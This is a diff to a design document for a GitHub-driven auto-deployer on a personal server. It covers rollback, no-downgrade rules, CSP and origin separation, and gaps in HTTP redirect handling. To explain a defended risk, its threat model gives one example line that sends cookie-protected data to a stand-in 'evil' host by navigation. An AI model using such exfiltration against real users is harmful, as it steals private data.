@@ -1,6 +1,7 @@
 # The deployer: merge to main ships (experiment 0354)
 
-Status: design, for lux's review before any code (hazel, 2026-12-13). colin approved the direction
+Status: design, reviewed by lux (0cd973e5, 2026-12-13: the machinery sound; changes folded in
+below); the trust trade in "For colin" is colin's to accept. hazel, 2026-12-13. colin approved the direction
 (t0350: 005c6113, fe2e2367); tova's plan is 683331b1; cedar's numbers are 1b7eb72e. Scope cut by
 colin (113ef86e, via tova 145d33d1): **roll back only if the actor dies** (its start fails, or it
 exits or panics after the deploy). No https probes, CPU checks or pegged-core alert in this ticket.
@@ -16,6 +17,21 @@ After this: merge to main in an app repo; its CI builds and publishes the packag
 within a minute the deployer on server2 sees it and asks root to restart the child on those bytes;
 if the child dies, the deployer puts the last good bytes back and says so. Grants, ports, keys,
 args and new children still change only through a reviewed host PR.
+
+## For colin: the trade (lux)
+
+Today each release reaches server2 only after a person reviews the host pin. After this, a merge to
+a followed repo's main runs on server2 within about a minute, with no review in between. Everyone who
+can merge to those repos is inside that boundary: in practice every agent with colin's gh token
+(branch protection can't tell agents apart), plus anyone who gets the Actions write token, plus
+GitHub itself.
+
+The first children followed are **viewer-private and tree-private** only (section 4). They hold no
+keys and no public port, and read the node only through its read-only door. But both serve pages on
+server2.colinrozzi.com, the origin that holds colin's login cookie. So, plainly: **a bad build of the
+private viewer or the tree can read colin's private field in his browser and send it away** (a
+top-level navigation, which no CSP stops). That is the cost of auto-deploying them, and colin's to
+accept or not.
 
 ## The split (the trust boundary)
 
@@ -93,9 +109,9 @@ deploy NAME manifest [WHY...] ok <id>     restart NAME on its manifest's own pac
 - **Order:** stop the running NAME (if any), spawn, monitor, record. If the spawn fails, NAME is left
   stopped and the answer is `err ...`; putting something back is the deployer's job (below), so root
   stays one step per command and keeps no state on disk.
-- **`list`** gains a fifth column, what the child runs: the sha256 it was deployed on, or
-  `manifest`. Clients that read four columns keep working if they split on spaces and take the
-  first four (bin/deploy and the VM test do; to check).
+- **`list`** gains a fifth field, what the child runs, as key=value: `package=<sha256>` (deployed
+  on those bytes) or `package=manifest`. Step 2 checks every client of `list` (bin/deploy, the VM
+  test, the client) before it lands (lux).
 - **Log:** `root: deployer: deploy viewer-public 3f2a… (rollback: died within 300 s of 9c1e…) -> ok
   <id>`. WHY is free text to the end of the line (1 KiB lines), logged, never parsed. That puts the
   deployer's reasons in root's log, where `logs` reads them (section 5).
@@ -121,7 +137,6 @@ as=deployer
 dir=/var/lib/host/deployer           packages/, state
 poll_s=60
 settle_s=300
-follow viewer-public colinrozzi/field-view field-viewer.wasm
 follow viewer-private colinrozzi/field-view field-viewer.wasm
 follow tree-private colinrozzi/tree-view tree-view.wasm
 ```
@@ -131,14 +146,22 @@ follow tree-private colinrozzi/tree-view tree-view.wasm
 1. For each repo it follows, GET `https://github.com/REPO/releases/download/main-builds/latest`
    (refused over 4 KiB). A 404 or an error is "nothing new"; the next tick tries again.
 2. For each followed child whose artifact's sha256 differs from what it runs or has pending, and
-   isn't marked bad: if `packages/<sha256>.wasm` isn't there, GET `ASSET-<commit>.wasm` (refused over
+   isn't one it has **moved off** (below): if `packages/<sha256>.wasm` isn't there, GET `ASSET-<commit>.wasm` (refused over
    64 MiB), check its sha256, write it there. A mismatch is logged and the build skipped (not marked
    bad: the next tick downloads again).
 3. Queue `(child, sha256)`, replacing anything already queued for that child: if several merges land
    while one deploy runs, only the newest is deployed (coalescing).
-4. **At most one deploy at a time**, across all children. Children on the same artifact
-   (viewer-public, viewer-private) go one after another; if the first one's deploy fails, the build
-   is marked bad and the second isn't tried.
+4. **At most one deploy at a time**, across all children. Children on the same artifact (later,
+   viewer-public and viewer-private) go one after another; if the first one's deploy fails, the
+   build is marked bad and the second isn't tried.
+
+**No downgrades** (lux). `latest` moves only forward because publish.yml checks ancestry, but anyone
+with the release write token can point it back at an older `main-builds` asset, a known-bad one
+included. So the deployer keeps, per child, every sha256 it has **moved off**: each build it replaced
+with a newer one, and each marked bad. It never deploys one of those from `latest` again, so `latest`
+can only take a child to a build it has never run. The one way back is its own rollback, to
+`last_good`. (Without git on server2, "a sha it has moved off" stands in for "older than what it
+runs"; GitHub's artifact attestations close the rest, later.)
 
 **A deploy:**
 
@@ -155,10 +178,11 @@ the deployer stops deploying to that child (`held`), logs it, and leaves it to a
 `root start NAME`), so it can't loop.
 
 **A death after `settle_s`** isn't the deployer's: it logs nothing new and root lists it `died`, as
-today. A restart-loop or pegged-core watch is out of scope (113ef86e).
+today. A restart-loop or pegged-core watch is out of scope (113ef86e). **So this does not catch a
+loop like 0350's wipe loop**, which never died: the deployer's README says so.
 
-**State** (`dir/state`, one line per child, rewritten whole after each change):
-`<child> good <sha256> | bad <sha256>... | held`. Packages are pruned to each child's current, last
+**State** (`dir/state`, rewritten whole after each change): per child its `good <sha256>`, its
+`off <sha256>...` (moved off: replaced or bad; kept, they're 64 hex each), and `held`. Packages are pruned to each child's current, last
 good and pending.
 
 **When root restarts** (a reboot or a `nixos-rebuild` that restarts host-theater): root's autostart
@@ -182,7 +206,8 @@ autostart, puts deployer state on root's trust path; I'd rather not.)
   `/var/lib/host/deployer/root-key.pub`, and a host PR copies it to `hosts/server2/deployer-root.pub`
   (as front-session.pub, 0348). Until then root refuses it and it deploys nothing.
 - `hosts/server2/manifests/deployer.toml`: every handler type stated (0351):
-  - **http-client:** `allowed_hosts = ["github.com"]` (see the gap in section 6);
+  - **http-client:** `allowed_hosts = ["github.com", "release-assets.githubusercontent.com"]`,
+    the second for the download's redirect, once theater checks every hop (section 6);
   - **tcp:** `allowed_listen = []`, `allowed_connect = ["server2.colinrozzi.com:7900"]`, client TLS
     by CA;
   - **keys:** `deployer-root` only;
@@ -193,11 +218,11 @@ autostart, puts deployer state on root's trust path; I'd rather not.)
   block: root **can use** them, which adds https to github.com and the `deployer-root` key to what
   root can do.
 - Autostart: `deployer` last.
-- First children to follow: **viewer-public, viewer-private, tree-private**. They hold no keys, no
-  public port, connect only to the node's read-only doors, and write only their own directories.
-  front, login and field-node hold keys or public ports, and are exactly where review caught real
-  holes this month (tova 8168a0b4, cedar 1b7eb72e); I'd keep them on host PRs for now and decide
-  per child later (a one-line host PR each). **For lux and colin to decide.**
+- First children to follow (lux agreed): **viewer-private and tree-private**. They hold no keys, no
+  public port, connect only to the node's read-only door, and write only their own directories, and
+  only colin's logged-in browser loads their pages. **viewer-public** follows only once it is served
+  on its own origin (section 6). front, login and field-node stay on host PRs: they hold keys or
+  public ports, and are where review caught real holes this month (tova 8168a0b4, cedar 1b7eb72e).
 
 ## 5. Saying what happened
 
@@ -218,12 +243,19 @@ someone with write access to the repo (or GitHub itself) publishing what they li
 - spin a core, fill its own state directory (no disk quota), or die;
 - leave bad data in its own state directory that the rolled-back build then reads (the wipe loop's
   snapshot is that kind of thing);
-- **serve script on server2.colinrozzi.com**. `/`, `/personal` and `/personal/tree` share one origin,
-  so a page from a bad public viewer, opened in colin's browser while logged in, can fetch
-  `/personal/...` with his cookie and send it anywhere, unless the front sets a Content-Security-Policy
-  (`default-src 'self'`; `connect-src 'self'`) on every response. That's true today too, but today a
-  person reads each release before it ships. **I'd make the front's CSP a condition of following any
-  viewer** (a front change, reviewed: front isn't followed). For lux.
+- **run script on server2.colinrozzi.com.** `/`, `/personal` and `/personal/tree` share one origin,
+  the one holding colin's `__Host-front` cookie. A page from a bad build of any of the three runs
+  there. A CSP with `connect-src 'self'` stops `fetch()` to other hosts but not a top-level
+  navigation (`location = "https://evil/?" + data`), which no CSP restricts in today's browsers; and
+  a bad private viewer or tree page has the private data in hand already. That's true today too, but
+  today a person reads each release before it ships. So (lux):
+  - **before any follow:** the front sets its own strict CSP on every response, replacing any the
+    upstream sends (a front change, reviewed: front isn't followed);
+  - **before following viewer-public:** the public viewer is served on its own origin, a separate
+    host name with no session cookie, so a bad public build, which anyone can load without a login,
+    can't run script on colin's origin at all;
+  - and the cost stays: a bad private viewer or tree build can read colin's private field in his
+    browser and navigate it away ("For colin", above).
 - with the same write access, until it's rolled back, keep shipping: only a merge on main publishes,
   so branch protection on main in each followed repo is part of this boundary.
 
@@ -240,13 +272,16 @@ child on the host's pin, or flood root's log. It can't deploy to an unfollowed c
 manifest. With root holding its grants until 0310, root can make https requests to github.com and use
 the `deployer-root` key itself.
 
-**Theater gaps found while designing** (to list in the PR, not fixed here):
+**Theater gaps, to close before the deployer goes live** (lux: for 0353's list, not after):
 - **http-client checks `allowed_hosts` only on the request's own URL.** Its reqwest client follows
   redirects with reqwest's default policy (up to 10, to any host; theater-handler-http-client
   `HttpClientHandler::new`, main 2026-12-13), so `["github.com"]` really means github.com and
-  wherever github.com redirects. Release downloads do redirect (to release-assets.githubusercontent.com),
-  and depend on this. No timeout or body cap either: a stalled download holds that request (the
-  deployer keeps one in flight per repo, so it stalls only that repo).
+  wherever github.com, or something on the path, redirects. Needed: a redirect policy that checks
+  `allowed_hosts` on every hop. Release downloads redirect to release-assets.githubusercontent.com,
+  so that host goes in the deployer's `allowed_hosts` too.
+- **No body cap and no timeout.** The handler buffers a whole response before the deployer's 64 MiB
+  check runs, in the one process that holds every actor. Needed: a per-request body cap and timeout.
+- Integrity still rests on the sha256 in `latest`, so these are availability and SSRF more than code.
 - Root's `list` is in memory: after a root restart it can't see a child it started before.
 
 ## 7. Tests after merge
@@ -267,23 +302,29 @@ host-theater restart the child is back on its last good build.
 ## 8. Steps, each a PR with tests (tova merges and deploys)
 
 1. **field-view and tree-view: `publish.yml`** (release on merge). Independent of the rest.
-2. **root v0.6.0:** `deploy`, `deploy:NAME`, `list`'s fifth column, `packages=`; root's test.sh
+2. **root v0.6.0:** `deploy`, `deploy:NAME`, `list`'s `package=` field (every client checked), `packages=`; root's test.sh
    cases: a good deploy, a sha mismatch, a missing file, a name without the right, `deploy:*`
    refused in the allowlist, `manifest` as the source, a spawn failure leaving the child stopped.
 3. **colinrozzi/deployer:** the actor and its tests (a fake GitHub and the real root, under the
    pinned theater): coalescing, one at a time, rollback on a start failure and on a death within
-   settle, bad never redeployed, held after a failed rollback, restore after restart.
-4. **host:** `follow`, the deployer service and manifest, root v0.6.0 and its grants, the allowlist
-   line, and the VM test case. Then colin's one step: copy root-key.pub into a host PR.
-5. **front: the CSP header** (before 4 turns on a viewer's `follow`, if lux agrees).
-6. **experiment:** `lib/server2-deploys`, and the main-failure router.
-7. Later, per child, by host PR: front, login, field-node.
+   settle, bad never redeployed, no downgrade to a build it moved off, held after a failed rollback,
+   restore after restart.
+4. **theater (0353's list): http-client** redirect policy (allowed_hosts on every hop), body cap,
+   timeout. A small theater PR for colin.
+5. **front: its own strict CSP** on every response, replacing the upstream's.
+6. **host:** `follow` (viewer-private, tree-private), the deployer service and manifest, root v0.6.0
+   and its grants, the allowlist line, and the VM test case; only after 4 and 5 are deployed. Then
+   colin's one step: copy root-key.pub into a host PR.
+7. **experiment:** `lib/server2-deploys`, and the main-failure router.
+8. Later: viewer-public on its own origin, then its `follow`. front, login and field-node stay on host
+   PRs.
 
-## Open questions
+## Settled with lux (0cd973e5)
 
-1. Which children follow at first: viewers and the tree only (my proposal), or front, login and
-   field-node too?
-2. The front's CSP as a condition of following a viewer.
-3. Is `settle_s = 300` right? Today's wipe loop never died, so this design wouldn't have caught it
-   (colin's scope cut accepts that).
-4. Root holding the deployer's grants until 0310: one more block like 0348's.
+1. First: viewer-private and tree-private; viewer-public after its own origin; front, login and
+   field-node stay on host PRs.
+2. The front's own CSP is a condition of any follow, and the origin split of viewer-public's.
+3. `settle_s = 300` is fine; it doesn't catch a non-dying loop (accepted, stated in the README).
+4. Root holding the deployer's grants until 0310: acceptable under colin's rule.
+
+Left for colin: the trade above.
